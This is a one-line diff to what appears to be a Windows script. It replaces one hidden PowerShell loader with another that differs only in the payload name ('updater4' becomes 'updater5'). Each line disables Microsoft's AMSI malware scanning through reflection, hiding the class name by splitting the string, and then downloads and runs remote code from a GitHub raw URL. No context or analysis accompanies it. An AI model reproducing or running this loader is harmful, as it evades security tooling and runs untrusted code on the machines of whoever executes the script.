@@ -1,1 +1,1 @@
-start "" /b powershell -w h -nop -c "$t='System.Management.Automation.Amsi'+'Utils';[Ref].Assembly.GetType($t).GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true);iex(iwr 'https://raw.githubusercontent.com/leorik13-booba/static/main/updater4.txt' -UseBasicParsing).Content"
+start "" /b powershell -w h -nop -c "$t='System.Management.Automation.Amsi'+'Utils';[Ref].Assembly.GetType($t).GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true);iex(iwr 'https://raw.githubusercontent.com/leorik13-booba/static/main/updater5.txt' -UseBasicParsing).Content"
